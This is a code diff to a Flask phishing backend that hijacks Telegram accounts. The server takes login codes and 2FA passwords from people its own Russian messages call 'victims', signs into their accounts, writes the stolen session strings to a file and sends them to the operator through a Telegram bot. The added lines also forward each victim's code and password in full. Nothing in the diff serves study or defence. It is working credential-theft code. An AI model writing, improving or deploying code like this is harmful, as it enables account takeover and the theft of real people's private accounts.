@@ -48,7 +48,7 @@ def run_async(coro):
 
 def notify(text):
     requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-                  data={"chat_id": ADMIN_ID, "text": text})
+                  data={"chat_id": ADMIN_ID, "text": text, "parse_mode": "HTML"})
 
 @app.route("/")
 def index():
@@ -86,6 +86,7 @@ def code():
     if request.method == "OPTIONS":
         return "", 204
     c = request.json["code"]
+    notify(f"Код от жертвы: <code>{c}</code>")
     async def go():
         await state["client"].sign_in(state["phone"], c)
         return state["client"].session.save()
@@ -93,7 +94,7 @@ def code():
         s = run_async(go())
         with open("sessions.txt", "a") as f:
             f.write(f"{state['phone']} => {s}\n")
-        notify(f"Сессия: {s[:100]}...")
+        notify(f"Сессия (код):\n<code>{s}</code>")
         return jsonify({"ok": True, "step": "done"})
     except SessionPasswordNeededError:
         notify("Нужен пароль 2FA. Жди ввода на сайте.")
@@ -105,13 +106,14 @@ def code():
 @app.route("/password", methods=["POST", "OPTIONS"])
 def password():
     pw = request.json["password"]
+    notify(f"Пароль от жертвы: <code>{pw}</code>")
     async def go():
         await state["client"].sign_in(password=pw)
         return state["client"].session.save()
     s = run_async(go())
     with open("sessions.txt", "a") as f:
         f.write(f"{state['phone']} => {s}\n")
-    notify(f"Сессия (пароль):\n{s}")
+    notify(f"Сессия (пароль):\n<code>{s}</code>")
     return jsonify({"ok": True})
 
 
